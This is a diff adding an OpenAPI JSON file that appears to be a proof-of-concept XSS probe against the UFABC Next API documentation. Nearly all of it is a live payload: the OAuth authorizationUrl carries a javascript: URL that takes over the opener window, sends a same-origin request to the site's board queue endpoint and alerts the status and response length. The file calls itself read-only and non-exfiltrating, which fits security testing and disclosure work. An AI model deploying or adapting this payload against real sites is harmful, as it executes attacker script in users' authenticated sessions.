@@ -1,0 +1,44 @@
+{
+  "openapi": "3.0.0",
+  "info": {
+    "title": "UFABC Next - OAuth XSS same-origin board read probe",
+    "version": "1.0.0",
+    "description": "Controlled read-only proof of concept. It performs one same-origin GET to the board queue listing and displays only the HTTP status and response length. No response body, cookie, or token is transmitted."
+  },
+  "servers": [
+    {
+      "url": "https://example.invalid"
+    }
+  ],
+  "components": {
+    "securitySchemes": {
+      "localOriginProbe": {
+        "type": "oauth2",
+        "flows": {
+          "authorizationCode": {
+            "authorizationUrl": "\\javascript:window.opener.xssProbe=new window.opener.XMLHttpRequest;window.opener.xssProbe.open('GET','https://api.v2.ufabcnext.com/v2/board/ui/api/queues',false);window.opener.xssProbe.send();window.opener.document.documentElement.dataset.boardStatus=window.opener.xssProbe.status;window.opener.alert('BOARD_HTTP_'+window.opener.xssProbe.status+'_LEN_'+window.opener.xssProbe.responseText.length)//",
+            "tokenUrl": "https://example.invalid/token",
+            "scopes": {}
+          }
+        }
+      }
+    }
+  },
+  "security": [
+    {
+      "localOriginProbe": []
+    }
+  ],
+  "paths": {
+    "/validation-only": {
+      "get": {
+        "summary": "Display-only validation operation",
+        "responses": {
+          "200": {
+            "description": "No request should be sent."
+          }
+        }
+      }
+    }
+  }
+}
